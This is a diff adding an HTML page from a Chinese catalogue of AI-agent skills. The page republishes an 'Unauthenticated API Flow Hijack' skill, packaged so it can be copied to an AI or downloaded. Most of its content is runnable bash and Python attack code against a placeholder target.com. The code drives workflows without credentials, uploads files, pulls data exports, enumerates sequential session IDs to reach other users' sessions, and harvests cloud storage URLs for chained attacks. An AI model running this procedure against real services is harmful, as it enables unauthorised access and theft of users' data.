@@ -1,0 +1,155 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Exploit unauthenticated multi-step API flows without credentials.">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>Unauthenticated API Flow Hijack · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>Unauthenticated API Flow Hijack</h1>
+<p class="lede">Exploit unauthenticated multi-step API flows without credentials.</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-unauth-api-flow-hijack-743759fbeb/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-unauth-api-flow-hijack-743759fbeb-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/recon/unauth-api-flow-hijack/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/recon/unauth-api-flow-hijack/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><p>Exploit API endpoints that implement a full business workflow (interview, application, checkout, onboarding) without requiring authentication at any step. Unlike simple data exposure, these flows allow an attacker to participate in — and manipulate — the application&#x27;s core business logic: submitting forms, uploading files, completing transactions, and exporting data. The entire state machine is accessible without credentials.</p><h4>When to Use</h4><ul><li>An API serves a multi-step workflow (start → step1 → step2 → ... → complete).</li><li>No authentication token, session cookie, or API key is required at any step.</li><li>The API returns session identifiers (UUIDs, tokens) that can be reused across steps.</li><li>The workflow includes file upload, data submission, or export functionality.</li><li>Error messages reveal the expected request format (validating that endpoints are live).</li></ul><h4>Prerequisites</h4><ul><li><code>terminal</code> with curl and python3.</li><li>Discovery of at least one API endpoint that accepts POST without authentication.</li><li>The endpoint returns an identifier (session ID, interview ID, token) that can be passed to subsequent steps.</li></ul><h4>How to Run</h4><pre><code class="language-bash"># Probe common flow-starting endpoints
+for ep in /start /api/start /api/v1/start /begin /init /api/init \
+          /start-interview /api/interview/start /api/session/start; do
+  code=$(curl --max-time 30 --connect-timeout 10 -sk -o /tmp/resp.json -w &quot;%{http_code}&quot; \
+    -X POST &quot;https://target.com$ep&quot; \
+    -H &quot;Content-Type: application/json&quot; -d &#x27;{}&#x27;)
+  if [ &quot;$code&quot; = &quot;200&quot; ] || [ &quot;$code&quot; = &quot;201&quot; ]; then
+    echo &quot;=== $ep ($code) ===&quot;
+    cat /tmp/resp.json | python3 -m json.tool 2&gt;/dev/null | head -20
+    # Extract any returned ID
+    cat /tmp/resp.json | python3 -c &quot;
+import sys,json,re
+try:
+    d=json.load(sys.stdin)
+    for k in d:
+        if any(x in k.lower() for x in [&#x27;id&#x27;,&#x27;token&#x27;,&#x27;session&#x27;,&#x27;key&#x27;]):
+            print(f&#x27;{k}: {d[k]}&#x27;)
+except: pass
+&quot;
+  fi
+done</code></pre><h4>Quick Detection</h4><pre><code class="language-bash"># Probe common flow-starting endpoints
+for ep in /start /api/start /api/v1/start /begin /init /api/init \
+          /start-interview /api/interview/start /api/session/start; do
+  code=$(curl --max-time 30 --connect-timeout 10 -sk -o /tmp/resp.json -w &quot;%{http_code}&quot; \
+    -X POST &quot;https://target.com$ep&quot; \
+    -H &quot;Content-Type: application/json&quot; -d &#x27;{}&#x27;)
+  if [ &quot;$code&quot; = &quot;200&quot; ] || [ &quot;$code&quot; = &quot;201&quot; ]; then
+    echo &quot;=== $ep ($code) ===&quot;
+    cat /tmp/resp.json | python3 -m json.tool 2&gt;/dev/null | head -20
+    # Extract any returned ID
+    cat /tmp/resp.json | python3 -c &quot;
+import sys,json,re
+try:
+    d=json.load(sys.stdin)
+    for k in d:
+        if any(x in k.lower() for x in [&#x27;id&#x27;,&#x27;token&#x27;,&#x27;session&#x27;,&#x27;key&#x27;]):
+            print(f&#x27;{k}: {d[k]}&#x27;)
+except: pass
+&quot;
+  fi
+done</code></pre><h4>Procedure</h4><h5>Phase 1 — Map the Flow</h5><p>Identify all steps by following the API&#x27;s natural progression:</p><pre><code class="language-python">import requests, json
+
+BASE = &quot;https://target.com&quot;
+session = requests.Session()
+
+# Step 1: Start the flow
+r = session.post(f&quot;{BASE}/api/flow/start&quot;, json={})
+data = r.json()
+flow_id = data.get(&quot;id&quot;) or data.get(&quot;sessionId&quot;) or data.get(&quot;token&quot;)
+print(f&quot;Started: {flow_id}&quot;)
+
+# Step 2-N: Follow the flow by submitting whatever the API asks for
+for step in range(1, 20):
+    # Try generic submissions — the API&#x27;s error messages will guide you
+    r = session.post(f&quot;{BASE}/api/flow/submit&quot;, json={
+        &quot;id&quot;: flow_id,
+        &quot;answer&quot;: &quot;test response&quot;,
+        &quot;data&quot;: {&quot;key&quot;: &quot;value&quot;}
+    })
+
+    resp = r.json()
+    print(f&quot;Step {step}: {resp.get(&#x27;currentStep&#x27;, &#x27;?&#x27;)} — {resp.get(&#x27;message&#x27;, &#x27;&#x27;)[:80]}&quot;)
+
+    # Check for completion or blocked paths
+    if resp.get(&quot;complete&quot;) or resp.get(&quot;error&quot;):
+        break
+
+    # Extract any requirements from the message
+    if &quot;required&quot; in str(resp).lower() or &quot;invalid&quot; in str(resp).lower():
+        print(f&quot;  Validation: {json.dumps(resp)[:200]}&quot;)</code></pre><h5>Phase 2 — Exploit File Upload</h5><p>If the flow includes file upload, test for unrestricted upload:</p><pre><code class="language-bash"># Test file upload without auth
+curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;https://target.com/api/flow/upload&quot; \
+  -F &quot;file=@test.pdf;type=application/pdf&quot; \
+  -F &quot;id=$FLOW_ID&quot; | python3 -m json.tool
+
+# The response often returns a public URL for the uploaded file
+# Check if uploads are stored in a public bucket</code></pre><h5>Phase 3 — Exploit Data Export</h5><p>Many flows offer export/download at completion:</p><pre><code class="language-bash"># Test export without auth
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.com/api/flow/export&quot; -o export.xlsx
+file export.xlsx  # Check if it&#x27;s a real file with data
+
+# Try export with different format parameters
+for fmt in xlsx csv json pdf xml; do
+  curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.com/api/flow/export?format=$fmt&quot; -o &quot;export.$fmt&quot;
+  [ -s &quot;export.$fmt&quot; ] &amp;&amp; echo &quot;export.$fmt: $(wc -c &lt; export.$fmt) bytes&quot;
+done</code></pre><h5>Phase 4 — Enumerate and Replay</h5><p>If session IDs are predictable or exposed, enumerate other sessions:</p><pre><code class="language-bash"># Check if IDs are sequential or enumerable
+for id in $(seq 1 100); do
+  code=$(curl --max-time 30 --connect-timeout 10 -sk -o /dev/null -w &quot;%{http_code}&quot; \
+    &quot;https://target.com/api/flow/status/$id&quot;)
+  [ &quot;$code&quot; = &quot;200&quot; ] &amp;&amp; echo &quot;Active: $id&quot;
+done
+
+# Test if old session IDs can be replayed
+curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;https://target.com/api/flow/submit&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;id&quot;: &quot;OLD_SESSION_ID&quot;, &quot;answer&quot;: &quot;replay test&quot;}&#x27;</code></pre><h5>Phase 5 — Chain with Storage Access</h5><p>If uploads go to a cloud storage bucket, chain with cloud attack skills:</p><pre><code class="language-bash"># Extract storage URLs from upload responses
+curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;https://target.com/api/flow/upload&quot; \
+  -F &quot;file=@test.pdf&quot; \
+  -F &quot;id=$FLOW_ID&quot; | python3 -c &quot;
+import sys, json, re
+data = sys.stdin.read()
+for url in re.findall(r&#x27;https?://[^\s\&quot;&lt;&gt;]+\.(?:supabase\.co|amazonaws\.com|storage\.googleapis\.com)[^\s\&quot;&lt;&gt;]*&#x27;, data):
+    print(f&#x27;STORAGE_URL: {url}&#x27;)
+&quot;</code></pre><h4>Pitfalls</h4><ul><li><strong>Rate limiting kills the flow.</strong> Multi-step APIs often have per-IP rate limits. Slow down between steps (0.5-1s delay).</li><li><strong>State expires.</strong> Some flows invalidate session IDs after a timeout. If steps start failing, restart the flow.</li><li><strong>Validation gates exist.</strong> The API may require valid data formats (email, phone, file type). Read error messages carefully — they tell you exactly what format is expected.</li><li><strong>Not every step is POST.</strong> Some flows use GET for status checks, PUT for updates, and DELETE for cancellation. Test all methods.</li><li><strong>The export may be empty.</strong> A freshly started flow produces an empty export. Run through the full flow before testing export.</li></ul><h4>Verification</h4><ol><li>Complete the full flow from start to finish without any authentication.</li><li>Verify each step produces a state change visible on subsequent steps (the flow progresses).</li><li>Confirm file uploads are stored and retrievable (check the returned URL).</li><li>Verify export produces real data (check file size and content).</li><li>If session IDs are enumerable, confirm cross-session access (access another session&#x27;s data).</li></ol><hr><h4>Related Skills</h4><ul><li><strong><code>api-noauth-hunt</code></strong> — Detecting API endpoints that lack authentication.</li><li><strong><code>hardcoded-credential-hunt</code></strong> — Finding passwords that unlock privileged steps within the flow.</li><li><strong><code>hunt-write-gap</code></strong> — POST/PUT endpoints that accept writes without requiring read authentication.</li><li><strong><code>hunt-idor</code></strong> — Exploiting insecure direct object references within flow session IDs.</li><li><strong><code>hunt-firebase</code></strong> / <strong><code>hunt-supabase</code></strong> — If uploads go to Firebase/Supabase storage.</li></ul></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/recon/unauth-api-flow-hijack">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>unauth-api-flow-hijack</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 36a3a8efbef64248eac2dcaec0c8272864dee582d70d6006f3591c498060fc44</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
